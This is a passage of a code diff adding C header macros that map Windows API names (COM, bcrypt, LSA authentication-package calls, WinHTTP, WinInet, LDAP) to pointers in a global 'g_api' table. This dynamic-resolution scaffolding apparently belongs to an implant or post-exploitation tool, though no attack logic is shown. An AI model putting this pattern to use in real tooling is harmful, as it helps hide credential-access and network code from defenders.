+#define CoUninitialize                  g_api.pCoUninitialize
+#define CreateStreamOnHGlobal           g_api.pCreateStreamOnHGlobal
+/* ── oleaut32 ───────────────────────────────────────────────────────────── */
+#define SafeArrayAccessData             g_api.pSafeArrayAccessData
+#define SafeArrayCreate                 g_api.pSafeArrayCreate
+#define SafeArrayDestroy                g_api.pSafeArrayDestroy
+#define SafeArrayGetElement             g_api.pSafeArrayGetElement
+#define SafeArrayGetLBound              g_api.pSafeArrayGetLBound
+#define SafeArrayGetUBound              g_api.pSafeArrayGetUBound
+#define SafeArrayPutElement             g_api.pSafeArrayPutElement
+#define SafeArrayUnaccessData           g_api.pSafeArrayUnaccessData
+#define SysAllocString                  g_api.pSysAllocString
+#define SysFreeString                   g_api.pSysFreeString
+#define VariantClear                    g_api.pVariantClear
+#define VariantInit                     g_api.pVariantInit
+/* ── bcrypt ─────────────────────────────────────────────────────────────── */
+#define BCryptCloseAlgorithmProvider    g_api.pBCryptCloseAlgorithmProvider
+#define BCryptCreateHash                g_api.pBCryptCreateHash
+#define BCryptDecrypt                   g_api.pBCryptDecrypt
+#define BCryptDestroyHash               g_api.pBCryptDestroyHash
+#define BCryptDestroyKey                g_api.pBCryptDestroyKey
+#define BCryptEncrypt                   g_api.pBCryptEncrypt
+#define BCryptExportKey                 g_api.pBCryptExportKey
+#define BCryptFinalizeKeyPair           g_api.pBCryptFinalizeKeyPair
+#define BCryptFinishHash                g_api.pBCryptFinishHash
+#define BCryptGenerateKeyPair           g_api.pBCryptGenerateKeyPair
+#define BCryptGenerateSymmetricKey      g_api.pBCryptGenerateSymmetricKey
+#define BCryptGenRandom                 g_api.pBCryptGenRandom
+#define BCryptHashData                  g_api.pBCryptHashData
+#define BCryptOpenAlgorithmProvider     g_api.pBCryptOpenAlgorithmProvider
+#define BCryptSetProperty               g_api.pBCryptSetProperty
+/* ── secur32 ────────────────────────────────────────────────────────────── */
+#define AcquireCredentialsHandleA       g_api.pAcquireCredentialsHandleA
+#define DeleteSecurityContext           g_api.pDeleteSecurityContext
+#define FreeContextBuffer               g_api.pFreeContextBuffer
+#define FreeCredentialsHandle           g_api.pFreeCredentialsHandle
+#define InitializeSecurityContextA      g_api.pInitializeSecurityContextA
+#define LsaCallAuthenticationPackage    g_api.pLsaCallAuthenticationPackage
+#define LsaConnectUntrusted             g_api.pLsaConnectUntrusted
+#define LsaDeregisterLogonProcess       g_api.pLsaDeregisterLogonProcess
+#define LsaFreeReturnBuffer             g_api.pLsaFreeReturnBuffer
+#define LsaLookupAuthenticationPackage  g_api.pLsaLookupAuthenticationPackage
+/* ── winhttp ────────────────────────────────────────────────────────────── */
+#define WinHttpAddRequestHeaders        g_api.pWinHttpAddRequestHeaders
+#define WinHttpCloseHandle              g_api.pWinHttpCloseHandle
+#define WinHttpConnect                  g_api.pWinHttpConnect
+#define WinHttpCrackUrl                 g_api.pWinHttpCrackUrl
+#define WinHttpOpen                     g_api.pWinHttpOpen
+#define WinHttpOpenRequest              g_api.pWinHttpOpenRequest
+#define WinHttpQueryDataAvailable       g_api.pWinHttpQueryDataAvailable
+#define WinHttpQueryHeaders             g_api.pWinHttpQueryHeaders
+#define WinHttpReadData                 g_api.pWinHttpReadData
+#define WinHttpReceiveResponse          g_api.pWinHttpReceiveResponse
+#define WinHttpSendRequest              g_api.pWinHttpSendRequest
+#define WinHttpSetOption                g_api.pWinHttpSetOption
+/* ── wininet ────────────────────────────────────────────────────────────── */
+#define HttpQueryInfoA                  g_api.pHttpQueryInfoA
+#define HttpSendRequestA                g_api.pHttpSendRequestA
+#define InternetReadFile                g_api.pInternetReadFile
+#define InternetWriteFile               g_api.pInternetWriteFile
+/* ── wldap32 ────────────────────────────────────────────────────────────── */
+#define ldap_initA                      g_api.pldap_initA
+#define ldap_simple_bind_sA             g_api.pldap_simple_bind_sA
+#define ldap_bind_sA                    g_api.pldap_bind_sA
+#define ldap_set_option                 g_api.pldap_set_option
+#define ldap_search_sA                  g_api.pldap_search_sA
+#define ldap_count_entries              g_api.pldap_count_entries
+#define ldap_first_entry                g_api.pldap_first_entry
+#define ldap_next_entry                 g_api.pldap_next_entry
+#define ldap_get_dnA                    g_api.pldap_get_dnA
+#define ldap_get_valuesA                g_api.pldap_get_valuesA
+#define ldap_get_values_lenA            g_api.pldap_get_values_lenA
+#define ldap_msgfree                    g_api.pldap_msgfree
+#define ldap_memfreeA                   g_api.pldap_memfreeA
+#define ldap_modify_sA                  g_api.pldap_modify_sA
+#define ldap_add_sA                     g_api.pldap_add_sA
+#define ldap_unbind                     g_api.pldap_unbind
+#define ldap_value_freeA                g_api.pldap_value_freeA
+#define ldap_value_free_len             g_api.pldap_value_free_len
+
+#endif
+#endif
